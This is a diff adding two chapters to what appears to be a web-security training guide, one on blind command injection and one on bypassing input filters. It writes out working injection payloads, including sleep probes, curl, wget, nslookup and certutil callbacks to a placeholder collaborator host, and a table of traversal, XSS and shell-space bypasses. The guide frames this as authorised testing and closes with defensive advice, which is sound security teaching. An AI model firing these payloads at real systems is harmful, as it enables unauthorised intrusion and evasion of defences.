@@ -356,6 +356,98 @@ return render_template_string("<h1>Hello {{ name }}</h1>", name=request.args.get
 
 ---
 
+## 5.12 Blind Command Injection (Complete Guide)
+
+In **normal** OS command injection, the server runs your command and prints its output right back in the HTTP response (for example, `uid=33(www-data)`). In **blind command injection**, the server still runs the command — it just **throws away the output**, returning a generic message like `"Thank you for your feedback!"`.
+
+> **Mental Model:** Imagine sliding a note under a locked office door. Nobody slides the answer back — so to prove someone read your note, you ask them to either **wait 5 seconds before unlocking the door** (time-based) or **ring your phone** (out-of-band / Collaborator).
+
+### Method 1: Time-Based Verification (Works in Community Edition)
+Inject a harmless delay command after a separator (`;`, `|`, `&&`, `` ` ``, `$()`, or newline `%0a`):
+
+| Target OS | Safe Delay Probe | Notes |
+| :--- | :--- | :--- |
+| **Linux / macOS** | `|| sleep 5 #` or `$(sleep 5)` | Simple, low CPU, built in everywhere |
+| **Linux (ICMP)** | `|| ping -c 5 127.0.0.1 #` | Fallback if `sleep` is blocked (5 pings ≈ 4 seconds) |
+| **Windows (CMD)** | `& timeout /t 5 /nobreak >nul &` | `timeout` fails in some non-interactive shells |
+| **Windows (Fallback)** | `& ping -n 6 127.0.0.1 >nul &` | Reliable across non-interactive CMD shells (~5 seconds) |
+
+**How to avoid false positives:** Check Burp Repeater's response timer (bottom-right) in an **alternating pattern**:
+1. Baseline normal request → e.g. `210 ms`
+2. `sleep 5` → e.g. `5,240 ms`
+3. `sleep 0` → e.g. `220 ms`
+4. `sleep 3` → e.g. `3,200 ms`
+
+If the server latency tracks your chosen number across multiple runs, the delay is real — not random network lag!
+
+### Method 2: Out-of-Band (OAST) Confirmation (Fastest & Cleanest)
+Point the server at a unique **Burp Collaborator** `[Pro Only]` or `interactsh` subdomain:
+- **DNS lookup (most reliable — bypasses strict HTTP egress filters):**
+  - `|| nslookup test1.YOUR-COLLAB #`
+  - `|| dig test1.YOUR-COLLAB #`
+  - `$(host test1.YOUR-COLLAB)`
+- **HTTP callback:**
+  - `|| curl https://test1.YOUR-COLLAB/ok #`
+  - `|| wget -qO- https://test1.YOUR-COLLAB/ok #`
+- **Windows:**
+  - `& nslookup test1.YOUR-COLLAB &`
+  - `& certutil -urlcache -split -f https://test1.YOUR-COLLAB/ok NUL &`
+
+Always put a unique label (`feedback1`, `email2`, `host3`) on each subdomain so you instantly know *which exact parameter* executed.
+
+### Method 3: Output Redirection (Local / Authorized Lab Only)
+If the app serves static files from a writable web root (such as `/var/www/html/images/`), authorized labs sometimes let you prove execution by writing a harmless text file (`whoami > /var/www/html/images/proof.txt`) and fetching `/images/proof.txt`. **Never write files onto production systems** unless explicitly permitted — stop at the minimal `sleep` or Collaborator DNS callback!
+
+### Common Blind Command Injection Mistakes
+- **Forgetting URL encoding:** In form bodies (`a=1&b=2`), raw `&` splits the parameter and raw `+` turns into a space! Always URL-encode `&` → `%26`, `;` → `%3b`, `#` → `%23`, and spaces → `%20` (or use **Ctrl+U** inside Burp Repeater).
+- **Skipping headers:** `User-Agent`, `Referer`, filenames, and `email` fields are frequently fed into shell commands (like mailers or image converters).
+- **Causing destructive impact:** Never run `rm`, reverse shells, cryptominers, or network scanners — a repeatable `sleep 5` or benign DNS lookup (`whoami` only when safe in a lab) is all you need for a Critical/High report.
+
+---
+
+## 5.13 Filtering Methods: Blocklists vs Allowlists & Bypass Guide
+
+Whenever you hit a security filter, WAF, or validation error, **stop guessing random payloads** and ask one calm question: *What kind of defense am I actually talking to?*
+
+### The 4 Layers of Input Defense
+| Defense Layer | Plain-English Meaning | Strength |
+| :--- | :--- | :--- |
+| **Input Validation** | Check whether input matches expected type/format (e.g., positive integer `1–100`) *before* using it | Strong first line of defense |
+| **Sanitization / Stripping** | Remove or alter "bad" characters (e.g., strip `<script>` or `../`) | Fragile if done with naive regexes or wrong order! |
+| **Output Encoding** | Convert `<` → `&lt;` right when printing into HTML/JS/CSS | Best defense against XSS when context-matched |
+| **Parameterized Queries / Safe APIs** | Keep data completely separate from code (`db.query('...? ', [val])`, `execFile('ping', [host])`) | Gold standard — stops injection at the root! |
+
+### Blocklists (Blacklists) vs Allowlists (Whitelists)
+- **Blocklist (Denylist):** *"Allow everything **except** these known-bad strings"* (e.g., reject `<script>`, `SELECT`, `../`, `127.0.0.1`).
+  - **Why blocklists keep breaking:** Attackers only need to find *one* spelling, encoding, synonym, or alternate syntax the developer forgot to ban!
+- **Allowlist (Whitelist):** *"Reject everything **except** these known-good values"* (e.g., `role` must be in `['member', 'viewer']`, or `sort` must match `['asc', 'desc']`).
+  - **When allowlists still break:** When implemented loosely — using **prefix/substring** checks (`url.includes('example.com')`), unanchored regexes, or trusting a different parser than the backend uses.
+
+### How Filters Break in Practice (Bypass Matrix)
+
+| Filter Mistake | Example Weak Rule | Why It Breaks (Classic Bypass) |
+| :--- | :--- | :--- |
+| **Single-pass stripping** | `str.replace('../', '')` once | `....//` collapses into `../`! Same with `<scr<script>ipt>` → `<script>` |
+| **Case sensitivity** | Blocks `<script>` or `select` | `<ScRiPt>`, `SeLeCt`, `sLeEp(5)` |
+| **Decode/check order bug** | Checks raw string *before* URL/JSON/HTML decoding | `%2e%2e%2f`, double-encoded `%252e%252e%252f`, Unicode `\u003cscript\u003e` |
+| **Blocked keyword / tag** | Blocks `<script>` or `alert` | Alternate tags (`<img src=x onerror=...>`, `<svg onload=...>`) or JS functions (`confirm`, `prompt`, `window['al'+'ert']`) |
+| **Blocked spaces** | Rejects whitespace in SQLi/CMDi | SQL comments `SELECT/**/1`; shell `${IFS}`, tabs `%09`, brace expansion `{cat,/etc/hostname}` |
+| **Weak prefix/suffix allowlist** | `url.startsWith('https://target.com')` | `https://target.com.attacker.test` or `https://target.com@attacker.test` |
+| **Unanchored regex allowlist** | `/^[a-z]+/` missing `$` at the end | `abc; sleep 5` passes because the *start* matched `abc`! |
+| **Client-side-only filter** | `<input maxlength="10" pattern="...">` | Browser checks are trivially bypassed by editing the request in Burp Repeater |
+| **Parser differential** | Proxy sees path `/public/../admin` differently from backend | Path normalization quirks (`/..;/admin`, `%2f`, backslashes `\`) |
+| **Null-byte / truncation quirks** | Legacy file checks reading only to extension or first token | Double extensions (`shell.php.jpg`), case variation (`shell.PhP`), trailing dots/spaces (Windows) |
+
+### How to Probe Any Filter Methodically in Repeater
+1. **Binary-search what gets blocked:** Send a plain word (`hello`), then individual characters (`<`, `>`, `'`, `"`, `(`, `)`, `;`, `/`, `\`) one by one. Note which ones return `403`, get stripped, or get encoded.
+2. **Test the boundary:** Does the filter block the *whole request* (WAF) or silently *rewrite* your string (app sanitizer)?
+3. **Match the transformation order:** Check whether URL-encoding, case mixing, alternate syntax, or nested tokens pass cleanly past the check while still being interpreted by the final sink.
+
+### How Developers Build Unbreakable Validation
+Prefer **strict, server-side allowlists** + **safe APIs** (parameterized queries, `execFile` without a shell, context-aware output encoding, `new URL()` host equality checks against an exact set). Always validate **after** canonicalizing/decoding to a single standard form — and never rely on a regex blocklist as your sole defense!
+
+---
+
 ## Go Do This Before Moving On
 
 Do not leave injection theory on paper — **watch responses change byte-by-byte in Repeater**:
